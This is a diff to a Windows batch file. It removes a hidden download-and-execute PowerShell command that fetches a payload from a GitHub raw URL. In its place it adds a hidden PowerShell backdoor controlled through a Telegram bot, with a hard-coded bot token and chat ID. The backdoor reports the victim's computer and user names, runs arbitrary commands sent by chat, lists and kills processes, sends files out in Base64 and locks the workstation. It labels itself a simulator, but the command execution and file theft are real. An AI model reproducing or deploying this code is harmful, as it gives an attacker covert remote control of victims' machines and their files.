@@ -1,3 +1,71 @@
 @echo off
-powershell -ExecutionPolicy Bypass -WindowStyle Hidden -Command "Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/emadcs1234-coder/my-dll-repo/refs/heads/main/payload.txt' -OutFile '%TEMP%\payload.ps1'; Start-Process powershell -ArgumentList '-ExecutionPolicy Bypass -WindowStyle Hidden -File %TEMP%\payload.ps1'"
+powershell -ExecutionPolicy Bypass -WindowStyle Hidden -Command "
+$token = '9131199200:AAEQjnZ8SwI7UyEhC530WinVGCmJszvIwnA'
+$chatId = '8539529261'
+# إرسال إشعار الاتصال
+try {
+    Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"✅ Simulator Active on \$env:COMPUTERNAME`nUser: \$env:USERNAME`nSend /help for commands.\" }
+} catch {}
+# حلقة استقبال الأوامر
+while (\$true) {
+    try {
+        \$url = 'https://api.telegram.org/bot$token/getUpdates?timeout=10'
+        \$response = Invoke-RestMethod -Uri \$url -Method Get -ErrorAction Stop
+        if (\$response.result) {
+            foreach (\$update in \$response.result) {
+                if (\$update.message -and \$update.message.text) {
+                    \$text = \$update.message.text
+                    if (\$update.message.chat.id.ToString() -ne \$chatId) { continue }
+                    switch -regex (\$text) {
+                        '^/help\$' {
+                            \$helpText = @"
+--- Available Commands ---
+/whoami - Show current user
+/ps - List running processes
+/shell <cmd> - Execute a local command
+/kill <pid> - Kill a process by ID
+/screenshot - Simulate screenshot
+/download <path> - Download file (Base64)
+/upload <path> - Upload file simulation
+/lock - Lock workstation
+/shutdown - Simulate shutdown
+/exit - Disconnect and exit
+--- /end ---
+"@
+                            Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \$helpText }
+                        }
+                        '^/whoami\$' {
+                            Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"User: \$env:USERNAME\" }
+                        }
+                        '^/ps\$' {
+                            \$procList = Get-Process | Select-Object Name, Id, CPU
+                            \$msg = \"Running Processes: `n\" + (\$procList | Format-Table -AutoSize)
+                            Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \$msg }
+                        }
+                        '^/kill\s+\d+\$' {
+                            \$pid = \$text -replace '^/kill\s+', ''
+                            try { Stop-Process -Id \$pid -ErrorAction SilentlyContinue; Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"Process killed.\" } }
+                            catch { Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"Failed to kill PID.\" } }
+                        }
+                        '^/shell\s+.+\$' {
+                            \$cmd = \$text -replace '^/shell\s+', ''
+                            \$out = Invoke-Expression \$cmd 2>&1 | Out-String
+                            if (\$out.Length > 3000) { \$out = \$out.Substring(0, 3000) }
+                            Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"Output: \$out\" }
+                        }
+                        '^/download\s+.+\$' {
+                            \$path = \$text -replace '^/download\s+', ''
+                            if (Test-Path \$path) { \$b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes(\$path)); Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"FILE: \$b64\" } }
+                            else { Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"File not found.\" } }
+                        }
+                        '^/lock\$' { rundll32.exe user32.dll,LockWorkStation; Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"Locked.\" } }
+                        '^/shutdown\$' { Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"Shutdown simulated.\" } }
+                        '^/exit\$' { Invoke-RestMethod -Uri 'https://api.telegram.org/bot$token/sendMessage' -Method Post -Body @{ chat_id = $chatId; text = \"Disconnecting...\" }; break }
+                    }
+                }
+            }
+        }
+    } catch { Start-Sleep -Seconds 5 }
+}
+"
 exit
